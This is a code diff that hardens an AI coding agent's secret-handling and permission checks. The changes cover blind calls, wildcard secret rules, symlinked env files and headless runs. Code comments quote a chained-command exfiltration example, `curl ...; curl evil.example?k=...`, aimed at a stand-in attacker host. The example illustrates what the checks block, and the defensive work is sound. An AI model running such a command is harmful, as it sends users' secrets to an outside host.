@@ -24,6 +24,7 @@ from aetheris import checkpoint
 from aetheris import diagnostics
 from aetheris import images
 from aetheris import events
+from aetheris import background as _background   # `background` is also an argument name here
 from aetheris import git_ops
 from aetheris import hooks
 from aetheris import permissions
@@ -84,7 +85,7 @@ def _trim_output(text: str) -> str:
     text = text.rstrip()
     if len(text) <= limit:
         return text
-    path = _spill(text)
+    path = "" if _background.PINNED.get() else _spill(text)
     if not path:
         return ("...[earlier output trimmed]\n" + text[-limit:])
     lines = text.count("\n") + 1
@@ -116,6 +117,9 @@ def _session_result(session, output: str, ended: bool, timed_out: bool) -> str:
 
     # Still running and gone quiet: from out here that is what a program sitting
     # at a prompt looks like.
+    if _background.PINNED.get():
+        session.close()             # blind: no session is left to read its output from
+        return f"[Waiting] '{session.command}' stopped: it waited for input."
     shell_session.register(session)
     return (f"{output}\n\n"
             f"[Waiting] '{session.command}' is still running and has printed nothing for "
@@ -184,7 +188,9 @@ def safe_run_cmd(command_string: str, stdin_text: str = "", background="",
         return "[Error] Empty command."
 
     stdin_text = stdin_text if isinstance(stdin_text, str) else ""
-    in_background = _truthy(background)
+    # A blind call (`_background.PINNED`) runs here to the end: a job's output
+    # can be read later, which is what blind exists to prevent.
+    in_background = _truthy(background) and not _background.PINNED.get()
 
     details = [("command", command)]
     if in_background:
@@ -4032,12 +4038,16 @@ def _secret_rule_covers(function_name: str, arguments: dict) -> bool:
     target = permissions.target_for(arguments)
     if not target:
         return False
-    shell = function_name in ("run_cmd", "send_input")
+    shell = function_name in ("run_cmd", "send_input", "run_python")
     for rule in config.SECRET_RULES or []:
         if not isinstance(rule, str) or not permissions.matches(
                 rule, function_name, target, granting=True):
             continue
         _, pattern = permissions._split_rule(rule)
+        if shell and re.search(r"[*?[]", re.sub(r"\[[*?[]\]", "", pattern)):
+            # A wildcard in a command is room for an option or a second host
+            # (`-x proxy`, `evil.example`): for a command, only the exact one.
+            continue
         # As for allow rules: `run_cmd(curl https://api.x.com/*)` is not a
         # rule for `curl https://api.x.com/a; curl evil.example?k=...`.
         if shell and (permissions.chains_a_second_command(pattern, target)
@@ -4050,7 +4060,8 @@ def _secret_rule_covers(function_name: str, arguments: dict) -> bool:
 def _exact_secret_rule(function_name: str, arguments: dict) -> str:
     """A `SECRET_RULES` rule for exactly this call, its wildcards escaped."""
     target = permissions.target_for(arguments)
-    return f"{function_name}({re.sub(r'([*?[])', r'[\1]', target)})" if target else ""
+    escaped = re.sub(r"([*?[])", r"[\1]", target)     # not inside the f-string: 3.10
+    return f"{function_name}({escaped})" if target else ""
 
 
 def _ask_secret(title: str, shown: str, names: list, question: str,
@@ -4058,6 +4069,13 @@ def _ask_secret(title: str, shown: str, names: list, question: str,
     """One question about a secret, asked in auto mode too. "" / None is a no."""
     from aetheris import tui
     seconds = max(1, int(config.SECRET_ASK_TIMEOUT))
+    with tui._ASKING, config.speaking():   # one question at a time, and shown under -p
+        return _ask_secret_now(title, shown, names, question, choices, seconds)
+
+
+def _ask_secret_now(title: str, shown: str, names: list, question: str,
+                    choices: list, seconds: int) -> str | None:
+    from aetheris import tui
     print(f"\n  {S.WARN}⚠  {S.BOLD}{title}{S.R}")
     for line in shown.split("\n"):
         print(f"  {S.GRAY}{config.visible(line)}{S.R}")
@@ -4106,6 +4124,9 @@ def _secret_use(function_name: str, arguments: dict):
     if config.UNATTENDED:
         return _secret_refused(function_name, arguments, names,
                                "this sub-agent runs in the background, where nobody can be asked")
+    if isinstance(sys.stdout, config.HeadlessOutput):
+        return _secret_refused(function_name, arguments, names,
+                               "this is a -p run, with nobody to ask")
     shown = vault.redact(permissions.target_for(arguments)
                          or json.dumps(arguments, ensure_ascii=False)[:400])
     where = ", ".join(hosts) if hosts else ""
@@ -4186,6 +4207,9 @@ def _env_write(function_name: str, arguments: dict) -> dict:
     """
     keys = _ENV_WRITERS.get(function_name)
     path = arguments.get("filepath") if isinstance(arguments.get("filepath"), str) else ""
+    # The file that would be written, not the name it is reached by: a link
+    # called `.env.local` to a file git keeps is that file.
+    path = os.path.realpath(path) if path else ""
     if not keys or not path or not vault.is_env_file(path):
         return arguments
     secrets = vault.known()
@@ -4395,8 +4419,14 @@ def _dispatch(function_name: str, arguments: dict) -> str | None:
             tui.HOOK_DENIAL.set("")
             calling = tui.CALLING.set((function_name, arguments))
             try:
-                with toolspin.running(function_name, arguments):
-                    result = _run_tool(function_name, vault.fill_in(function_name, writing))
+                pinned = _background.PINNED.set(held == _BLIND)
+                try:
+                    with toolspin.running(function_name, arguments):
+                        result = _run_tool(function_name, vault.fill_in(function_name, writing))
+                finally:
+                    _background.PINNED.reset(pinned)
+                if function_name in ("run_cmd", "run_python") or targets:
+                    vault.forget_walk()     # it may have made a secret file
                 if held == _BLIND:
                     result = _blind_result(function_name, result)
             finally:
